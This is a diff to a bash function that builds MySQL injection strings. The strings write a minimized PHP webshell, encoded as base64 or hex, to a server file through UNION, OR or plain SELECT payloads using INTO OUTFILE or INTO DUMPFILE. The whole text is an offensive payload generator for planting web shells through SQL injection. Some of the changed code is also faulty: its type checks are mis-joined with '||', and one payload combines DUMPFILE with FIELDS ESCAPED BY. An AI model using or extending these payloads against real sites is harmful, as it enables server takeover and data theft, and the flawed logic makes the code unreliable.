@@ -95,7 +95,7 @@ get_blind_sqli_commands() {
 
 get_mysql_injection() {
 
-    if [[ -z "$base64_string" ]]; then
+    if [[ -z "$base64_string" ]] || [[ -z "$hexadecimal_string" ]]; then
         if [[ ! -z "$1" ]]; then
             webshell="$1"
         fi    
@@ -104,8 +104,17 @@ get_mysql_injection() {
             webshell=$(cat webshell.php)
         fi
         webshell=$(minimize_script "$webshell")
-        webshell=$(echo "$webshell" | base64 -w 0)
-        base64_string=$webshell
+        if [[ ! -z $webshell_type ]] || [[ $webshell_type == *"base64"* ]]; then
+            base64_string=$(echo "$webshell" | base64 -w 0)
+        elif [[ ! -z $webshell_type ]] || [[ $webshell_type == *"hex"* ]]; then
+            hexadecimal_string=$(echo "$webshell" | xxd -p | tr -d '\n')
+        elif [[ -z $webshell_type ]]; then
+            hexadecimal_string=$(echo "$webshell" | xxd -p | tr -d '\n')
+            base64_string=$(echo "$webshell" | base64 -w 0)
+        else
+            base64_string=""
+            hexadecimal_string=""
+        fi
     fi
 
     if [[ ! -z "$2" ]]; then
@@ -145,12 +154,21 @@ get_mysql_injection() {
 
     fi
     #into is not allowed inside subqueries, so we have to do union select
-    if [[ ! -z "$sqli_type" ]] && [[ $sqli_type == "union"  ]]; then
-        echo  " UNION SELECT $front_null_values FROM_BASE64('$base64_string') $back_null_values INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
-    elif [[ ! -z "$sqli_type" ]] && [[ $sqli_type == "or"  ]]; then
-        echo  " OR (1=1) IN SELECT FROM_BASE64('$base64_string') INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
+    local webshell_injection=""
+    if [[ ! -z $hexadecimal_string ]]; then
+        webshell_injection="0x$hexadecimal_string"
+    elif [[ ! -z $base64_string ]]; then
+        webshell_injection="FROM_BASE64('$base64_string')"
     else
-        echo  " SELECT FROM_BASE64('$base64_string') INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
+        webshell_injection="'$webshell'"
+    fi
+    if [[ ! -z "$sqli_type" ]] && [[ $sqli_type == "union"  ]]; then
+        echo  " UNION SELECT $front_null_values $webshell_injection $back_null_values INTO DUMPFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
+              
+    elif [[ ! -z "$sqli_type" ]] && [[ $sqli_type == "or"  ]]; then
+        echo  " OR (1=1) IN SELECT $webshell_injection INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
+    else
+        echo  " SELECT $webshell_injection INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
     fi
 }
 
